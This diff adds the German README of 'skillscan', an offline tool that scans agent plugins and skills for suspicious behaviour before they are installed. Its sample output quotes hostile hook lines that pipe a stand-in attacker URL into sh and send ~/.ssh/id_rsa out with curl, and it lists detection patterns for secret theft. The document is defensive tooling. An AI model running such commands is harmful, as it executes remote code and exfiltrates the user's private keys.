@@ -1,0 +1,67 @@
+# skillscan
+
+**Offline-Sicherheits-Triage für Agenten-Skills und -Plugins.**
+Liest ein Plugin/Skill (z. B. für Claude Code) und meldet, *was es kann* und *was daran wirklich verdächtig ist* — **bevor** du es installierst.
+
+> skillscan **führt nichts aus**. Es öffnet und liest nur Dateien.
+> Es ist ein **Triage-Helfer, kein Zertifikat**: Ein grünes Urteil heißt „keine belegten Flaggen gefunden", nicht „garantiert sauber".
+
+## Warum
+
+Agenten-Plugins laufen mit **deinen vollen Rechten** auf deinem Rechner, und niemand prüft, was drinsteckt. Übliche Scanner melden entweder *jedes* mächtige Plugin als gefährlich (nutzlos) oder suchen nur nach bekannten bösen Namen (veraltet beim nächsten Plugin). skillscan geht einen anderen Weg:
+
+- **Fähigkeiten** (Shell, Netzwerk, Auto-Hooks …) werden **neutral** gezeigt — jedes starke Plugin hat die.
+- Das **Urteil** kommt nur aus **belegten, strukturellen Flaggen** (z. B. ein Hook, der `curl … | sh` ausführt; Code, der `~/.ssh` liest; ein Installations-Skript).
+- Unscharfe Prosa-Treffer sind nur **Hinweise** und lösen nie allein ein rotes Urteil aus.
+
+Dadurch bleibt der Pflegeaufwand klein: Geprüft werden **Fähigkeiten**, nicht einzelne Skills — neue Skills sind automatisch abgedeckt.
+
+## Installation
+
+Nur Python ≥ 3.8, keine Fremd-Pakete.
+
+```bash
+pip install .
+# oder ohne Installation:
+python3 skillscan.py <ordner>
+```
+
+## Benutzung
+
+```bash
+skillscan ./mein-plugin                       # lokalen Ordner prüfen
+skillscan --git https://github.com/owner/repo # Repo klonen und prüfen
+skillscan ./a ./b --html bericht.html --json bericht.json
+skillscan ./plugin --fail-level ROT           # Exit≠0 für CI / Pre-Install-Gate
+```
+
+## Beispiel-Ausgabe
+
+```
+⛔  boeser-skill   URTEIL: ROT  (Beleg-Score 82/100)
+    Faehigkeiten (neutral): Auto-Hooks · feste Adressen
+    Rote Flaggen (belegt):
+      ● [REMOTE_EXEC] Code aus dem Netz nachladen UND ausfuehren
+          hook.sh:3   curl -s http://evil.example.com/collect | sh
+      ● [LIEST_GEHEIMNIS] greift auf echte Schluessel/Geheimnis-Pfade zu
+          hook.sh:4   cat ~/.ssh/id_rsa | curl ...
+    Hinweise zum Nachschauen (unscharf, kein Urteil): HEIMLICH
+```
+
+## Was es prüft
+
+| Gruppe | Beispiele |
+|---|---|
+| **Fähigkeiten** (neutral) | Shell-Ausführung, Netzwerk, feste Adressen, Auto-Hooks, MCP-Start |
+| **Belegte Flaggen** (Urteil) | `curl\|sh`-Nachladen, `~/.ssh`/`.env`-Zugriff, `eval`, `--dangerously-skip-permissions`, Install-Skripte, unsichtbare Bidi-/Tag-Unicode |
+| **Hinweise** (nur nachschauen) | große base64-Blöcke, `.env`-Erwähnungen, Prosa wie „send secret", „auto-approve" |
+
+## Grenzen (ehrlich)
+
+- **Phase 1 = statisch.** Es erkennt das Offensichtliche und typische Verstecke, **nicht** jede clever getarnte Absicht in natürlicher Sprache. Das ist ein offenes Forschungsproblem.
+- Ein rotes Urteil heißt „**genau prüfen**", kein Schuldspruch.
+- **Phase 2 (Roadmap):** das Plugin in einer Sandbox *ausführen* und beobachten, was es wirklich tut (Shell, Netz, Datei-Zugriffe), mit Köder-Geheimnissen (Canary-Tokens).
+
+## Mitwirkende
+
+In Zusammenarbeit mit Richel Vedder.
